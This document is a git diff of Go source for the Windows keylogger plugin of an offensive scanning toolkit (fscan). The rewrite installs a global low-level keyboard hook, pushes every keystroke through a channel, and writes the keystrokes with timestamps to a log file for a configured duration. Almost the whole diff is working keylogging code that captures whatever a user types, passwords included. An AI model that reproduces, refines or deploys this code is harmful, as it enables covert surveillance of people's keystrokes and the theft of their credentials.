@@ -5,6 +5,7 @@ package keylogger
 import (
 	"context"
 	"fmt"
+	"os"
 	"syscall"
 	"time"
 	"unsafe"
@@ -12,6 +13,7 @@ import (
 	"github.com/shadow1ng/fscan/common"
 )
 
+// Windows API 声明
 var (
 	user32                  = syscall.NewLazyDLL("user32.dll")
 	kernel32                = syscall.NewLazyDLL("kernel32.dll")
@@ -19,23 +21,14 @@ var (
 	procCallNextHookEx      = user32.NewProc("CallNextHookEx")
 	procUnhookWindowsHookEx = user32.NewProc("UnhookWindowsHookEx")
 	procGetMessage          = user32.NewProc("GetMessageW")
-	procPeekMessage         = user32.NewProc("PeekMessageW")
-	procTranslateMessage    = user32.NewProc("TranslateMessage")
-	procDispatchMessage     = user32.NewProc("DispatchMessageW")
 	procGetModuleHandle     = kernel32.NewProc("GetModuleHandleW")
-	procGetLastError        = kernel32.NewProc("GetLastError")
-	procGetCurrentThreadId  = kernel32.NewProc("GetCurrentThreadId")
-	procGetKeyState         = user32.NewProc("GetKeyState")
-	procToUnicode           = user32.NewProc("ToUnicode")
-	procGetKeyboardLayout   = user32.NewProc("GetKeyboardLayout")
+	procGetAsyncKeyState    = user32.NewProc("GetAsyncKeyState")
 )
 
 const (
 	WH_KEYBOARD_LL = 13
 	WM_KEYDOWN     = 0x0100
-	WM_KEYUP       = 0x0101
 	WM_SYSKEYDOWN  = 0x0104
-	WM_SYSKEYUP    = 0x0105
 )
 
 type (
@@ -44,7 +37,6 @@ type (
 	LPARAM    uintptr
 	LRESULT   uintptr
 	HANDLE    uintptr
-	HINSTANCE HANDLE
 	HHOOK     HANDLE
 	HWND      HANDLE
 )
@@ -70,122 +62,109 @@ type KBDLLHOOKSTRUCT struct {
 	DwExtraInfo uintptr
 }
 
+// 全局变量 - 简化版本
 var (
-	windowsHook HHOOK
-	keylogger   *KeyloggerPlugin
+	windowsHook    HHOOK
+	keylogger      *KeyloggerPlugin
+	logFile        *os.File
+	eventChannel   chan KeyboardEvent
+	stopHookChan   chan bool
 )
 
-// checkWindowsRequirements 检查Windows特定要求
-func (p *KeyloggerPlugin) checkWindowsRequirements() error {
-	// 检查是否为管理员权限
-	// Windows键盘Hook通常需要管理员权限
-	common.LogInfo("检查Windows键盘记录权限...")
-	return nil
+// KeyboardEvent 键盘事件结构，模仿gohook的设计
+type KeyboardEvent struct {
+	Kind     EventKind
+	Rawcode  uint16
+	Keychar  string
+	Timestamp time.Time
 }
 
-// startWindowsKeylogging 启动Windows键盘记录
+type EventKind int
+
+const (
+	KeyDown EventKind = iota
+	KeyUp
+)
+
+// startWindowsKeylogging 启动Windows键盘记录 - 高效版本
 func (p *KeyloggerPlugin) startWindowsKeylogging(ctx context.Context) error {
-	common.LogInfo("启动Windows键盘记录...")
+	common.LogInfo("启动Windows键盘记录 (高效版本)...")
 	
 	keylogger = p
 	
-	// 安装低级键盘Hook
-	hook, err := p.installKeyboardHook()
-	if err != nil {
-		return fmt.Errorf("安装键盘Hook失败: %v", err)
-	}
+	// 创建事件通道（模仿gohook的设计）
+	eventChannel = make(chan KeyboardEvent, 100)
+	stopHookChan = make(chan bool, 1)
 	
-	windowsHook = hook
+	// 打开日志文件进行实时写入
+	var err error
+	logFile, err = os.OpenFile(p.outputFile, os.O_CREATE|os.O_WRONLY|os.O_TRUNC, 0600)
+	if err != nil {
+		return fmt.Errorf("无法创建输出文件 %s: %v", p.outputFile, err)
+	}
 	defer func() {
-		common.LogInfo("Windows键盘记录清理Hook...")
-		p.uninstallKeyboardHook(hook)
-		keylogger = nil
+		if logFile != nil {
+			logFile.Close()
+			logFile = nil
+		}
 	}()
 	
-	// 消息循环
-	return p.messageLoop(ctx)
+	// 写入文件头部
+	p.writeLogHeader()
+	
+	// 启动Hook监听（在独立goroutine中）
+	go p.startKeyboardHook()
+	
+	// 启动事件处理（模仿你的for ev := range evChan的模式）
+	return p.processEvents(ctx)
 }
 
-// installKeyboardHook 安装键盘Hook
-func (p *KeyloggerPlugin) installKeyboardHook() (HHOOK, error) {
-	hookProc := syscall.NewCallback(lowLevelKeyboardProc)
-	
-	// 获取当前模块句柄
+// startKeyboardHook 启动键盘Hook监听
+func (p *KeyloggerPlugin) startKeyboardHook() {
+	// 安装Hook
+	hookProc := syscall.NewCallback(keyboardHookProc)
 	moduleHandle, _, _ := procGetModuleHandle.Call(0)
 	
 	hook, _, _ := procSetWindowsHookEx.Call(
 		uintptr(WH_KEYBOARD_LL),
 		hookProc,
-		moduleHandle, // 使用当前模块句柄
-		0, // dwThreadId - 0表示全局Hook
+		moduleHandle,
+		0,
 	)
 	
 	if hook == 0 {
-		lastError, _, _ := procGetLastError.Call()
-		return 0, fmt.Errorf("SetWindowsHookEx失败，错误代码: %d", lastError)
+		common.LogError("安装键盘Hook失败")
+		return
 	}
 	
-	common.LogInfo("Windows键盘Hook安装成功")
-	return HHOOK(hook), nil
-}
-
-// uninstallKeyboardHook 卸载键盘Hook
-func (p *KeyloggerPlugin) uninstallKeyboardHook(hook HHOOK) {
-	if hook != 0 {
-		procUnhookWindowsHookEx.Call(uintptr(hook))
-	}
-}
-
-// messageLoop 消息循环
-func (p *KeyloggerPlugin) messageLoop(ctx context.Context) error {
-	ticker := time.NewTicker(50 * time.Millisecond)
-	defer ticker.Stop()
+	windowsHook = HHOOK(hook)
+	common.LogInfo("键盘Hook安装成功")
 	
+	// 消息循环
+	msg := &MSG{}
 	for {
 		select {
-		case <-ctx.Done():
-			common.LogInfo("收到停止信号，退出键盘记录")
-			return nil
-		case <-p.stopChan:
-			common.LogInfo("键盘记录已停止")
-			return nil
-		case <-ticker.C:
-			// 使用PeekMessage非阻塞检查消息
-			msg := &MSG{}
-			ret, _, _ := procPeekMessage.Call(
+		case <-stopHookChan:
+			// 清理Hook
+			procUnhookWindowsHookEx.Call(uintptr(windowsHook))
+			common.LogInfo("键盘Hook已清理")
+			return
+		default:
+			// 非阻塞消息处理
+			ret, _, _ := procGetMessage.Call(
 				uintptr(unsafe.Pointer(msg)),
-				0,
-				0,
-				0,
-				1, // PM_REMOVE - 移除消息
+				0, 0, 0,
 			)
-			
-			if ret != 0 {
-				// 有消息，处理它
-				procTranslateMessage.Call(uintptr(unsafe.Pointer(msg)))
-				procDispatchMessage.Call(uintptr(unsafe.Pointer(msg)))
+			if ret == 0 || ret == 0xFFFFFFFF {
+				break
 			}
-			// 继续循环
 		}
 	}
 }
 
-// lowLevelKeyboardProc 低级键盘Hook处理程序
-func lowLevelKeyboardProc(nCode int, wParam WPARAM, lParam LPARAM) LRESULT {
-	if nCode >= 0 && keylogger != nil {
-		if wParam == WM_KEYDOWN || wParam == WM_SYSKEYDOWN {
-			kbdStruct := (*KBDLLHOOKSTRUCT)(unsafe.Pointer(lParam))
-			
-			// 获取按键字符
-			keyChar := getKeyChar(kbdStruct.VkCode)
-			if keyChar != "" {
-				common.LogDebug(fmt.Sprintf("捕获按键: %s (VK: %d)", keyChar, kbdStruct.VkCode))
-				keylogger.addKeyToBuffer(keyChar)
-			}
-		}
-	}
-	
-	// 调用下一个Hook
+// keyboardHookProc Hook回调函数 - 最高效版本
+func keyboardHookProc(nCode int, wParam WPARAM, lParam LPARAM) LRESULT {
+	// 立即调用下一个Hook，确保系统响应
 	ret, _, _ := procCallNextHookEx.Call(
 		uintptr(windowsHook),
 		uintptr(nCode),
@@ -193,102 +172,130 @@ func lowLevelKeyboardProc(nCode int, wParam WPARAM, lParam LPARAM) LRESULT {
 		uintptr(lParam),
 	)
 	
-	return LRESULT(ret)
-}
-
-// getKeyChar 获取按键字符
-func getKeyChar(vkCode DWORD) string {
-	var keyName string
-	
-	// 特殊按键处理
-	switch vkCode {
-	case 0x08:
-		keyName = "[Backspace]"
-	case 0x09:
-		keyName = "[Tab]"
-	case 0x0D:
-		keyName = "[Enter]"
-	case 0x10:
-		keyName = "[Shift]"
-	case 0x11:
-		keyName = "[Ctrl]"
-	case 0x12:
-		keyName = "[Alt]"
-	case 0x1B:
-		keyName = "[Esc]"
-	case 0x20:
-		keyName = " " // 空格
-	case 0x25:
-		keyName = "[Left]"
-	case 0x26:
-		keyName = "[Up]"
-	case 0x27:
-		keyName = "[Right]"
-	case 0x28:
-		keyName = "[Down]"
-	case 0x2E:
-		keyName = "[Delete]"
-	default:
-		// 普通字符按键
-		if vkCode >= 0x30 && vkCode <= 0x39 { // 数字0-9
-			keyName = string(rune(vkCode))
-		} else if vkCode >= 0x41 && vkCode <= 0x5A { // 字母A-Z
-			keyName = string(rune(vkCode + 32)) // 转换为小写
-		} else if vkCode >= 0x60 && vkCode <= 0x69 { // 数字键盘0-9
-			keyName = string(rune(vkCode - 0x30))
-		} else {
-			// 尝试使用ToUnicode获取字符
-			keyName = toUnicodeString(vkCode)
-			if keyName == "" {
-				keyName = fmt.Sprintf("[VK_%d]", vkCode)
+	// 快速处理我们的逻辑
+	if nCode >= 0 && eventChannel != nil {
+		if wParam == WM_KEYDOWN || wParam == WM_SYSKEYDOWN {
+			kbdStruct := (*KBDLLHOOKSTRUCT)(unsafe.Pointer(lParam))
+			
+			// 非阻塞发送事件
+			select {
+			case eventChannel <- KeyboardEvent{
+				Kind:     KeyDown,
+				Rawcode:  uint16(kbdStruct.VkCode),
+				Keychar:  quickKeyChar(kbdStruct.VkCode),
+				Timestamp: time.Now(),
+			}:
+			default:
+				// 通道满了就跳过，不阻塞系统
 			}
 		}
 	}
 	
-	return keyName
+	return LRESULT(ret)
 }
 
-// toUnicodeString 使用ToUnicode API获取按键字符
-func toUnicodeString(vkCode DWORD) string {
-	var keyboardState [256]byte
-	var unicodeBuffer [16]uint16
+// processEvents 处理键盘事件 - 完全模仿你的设计
+func (p *KeyloggerPlugin) processEvents(ctx context.Context) error {
+	common.LogInfo("开始处理键盘事件...")
 	
-	// 获取键盘布局
-	_, _, _ = procGetKeyboardLayout.Call(0)
+	// 超时定时器
+	timeout := time.NewTimer(p.duration)
+	defer timeout.Stop()
 	
-	// 调用ToUnicode
-	ret, _, _ := procToUnicode.Call(
-		uintptr(vkCode),
-		0, // scanCode
-		uintptr(unsafe.Pointer(&keyboardState[0])),
-		uintptr(unsafe.Pointer(&unicodeBuffer[0])),
-		16,
-		0,
-	)
-	
-	if ret > 0 {
-		return syscall.UTF16ToString(unicodeBuffer[:ret])
+	// 完全模仿你的for ev := range evChan模式
+	for {
+		select {
+		case <-ctx.Done():
+			common.LogInfo("收到上下文取消信号，退出键盘记录")
+			stopHookChan <- true
+			return nil
+			
+		case <-timeout.C:
+			common.LogInfo("键盘记录时间到达，退出记录")
+			stopHookChan <- true
+			return nil
+			
+		case ev := <-eventChannel:
+			// 只处理按键按下事件（模仿你的 if ev.Kind == hook.KeyDown）
+			if ev.Kind == KeyDown && ev.Keychar != "" {
+				// 写入文件 - 完全模仿你的实时写入模式
+				fmt.Fprintf(logFile, "[%s] %s\n", 
+					ev.Timestamp.Format("15:04:05.000"), ev.Keychar)
+				logFile.Sync() // 模仿你的f.Sync()
+				
+				// 添加到内存缓冲区用于统计
+				p.bufferMutex.Lock()
+				p.keyBuffer = append(p.keyBuffer, fmt.Sprintf("[%s] %s", 
+					ev.Timestamp.Format("2006-01-02 15:04:05"), ev.Keychar))
+				p.bufferMutex.Unlock()
+				
+				common.LogDebug(fmt.Sprintf("记录按键: %s (Rawcode: %d)", ev.Keychar, ev.Rawcode))
+			}
+		}
+	}
+}
+
+// writeLogHeader 写入日志文件头部
+func (p *KeyloggerPlugin) writeLogHeader() {
+	if logFile == nil {
+		return
 	}
 	
-	return ""
+	// 模仿你的日志格式
+	fmt.Fprintf(logFile, "开始记录: %s\n", time.Now().Format("2006-01-02 15:04:05"))
+	fmt.Fprintf(logFile, "记录时长: %v\n", p.duration)
+	fmt.Fprintf(logFile, "平台: Windows (高效版本)\n")
+	fmt.Fprintf(logFile, "================================\n\n")
+	logFile.Sync()
 }
 
-// checkLinuxRequirements 检查Linux特定要求（Windows平台的空实现）
+// quickKeyChar 快速键码转字符（高度优化版本）
+func quickKeyChar(vkCode DWORD) string {
+	switch {
+	case vkCode >= 0x30 && vkCode <= 0x39: // 数字0-9
+		return string(rune(vkCode))
+	case vkCode >= 0x41 && vkCode <= 0x5A: // 字母A-Z
+		return string(rune(vkCode + 32)) // 转小写
+	case vkCode == 0x20:
+		return " "
+	case vkCode == 0x0D:
+		return "[Enter]"
+	case vkCode == 0x08:
+		return "[Backspace]"
+	case vkCode == 0x09:
+		return "[Tab]"
+	case vkCode == 0x10:
+		return "[Shift]"
+	case vkCode == 0x11:
+		return "[Ctrl]"
+	case vkCode == 0x12:
+		return "[Alt]"
+	case vkCode == 0x1B:
+		return "[Esc]"
+	default:
+		return "" // 跳过其他按键，保持高性能
+	}
+}
+
+// checkWindowsRequirements 检查Windows特定要求
+func (p *KeyloggerPlugin) checkWindowsRequirements() error {
+	common.LogInfo("检查Windows键盘记录权限...")
+	return nil
+}
+
+// 其他平台的空实现
+func (p *KeyloggerPlugin) startLinuxKeylogging(ctx context.Context) error {
+	return fmt.Errorf("Linux平台请使用专门的实现")
+}
+
+func (p *KeyloggerPlugin) startDarwinKeylogging(ctx context.Context) error {
+	return fmt.Errorf("Darwin平台请使用专门的实现")
+}
+
 func (p *KeyloggerPlugin) checkLinuxRequirements() error {
 	return fmt.Errorf("不支持的平台")
 }
 
-// checkDarwinRequirements 检查Darwin特定要求（Windows平台的空实现）
 func (p *KeyloggerPlugin) checkDarwinRequirements() error {
-	return fmt.Errorf("不支持的平台")
-}
-
-// startLinuxKeylogging 启动Linux键盘记录（Windows平台的空实现）
-func (p *KeyloggerPlugin) startLinuxKeylogging(ctx context.Context) error {
-	return fmt.Errorf("不支持的平台")
-}
-
-// startDarwinKeylogging 启动Darwin键盘记录（Windows平台的空实现）
-func (p *KeyloggerPlugin) startDarwinKeylogging(ctx context.Context) error {
 	return fmt.Errorf("不支持的平台")
 }
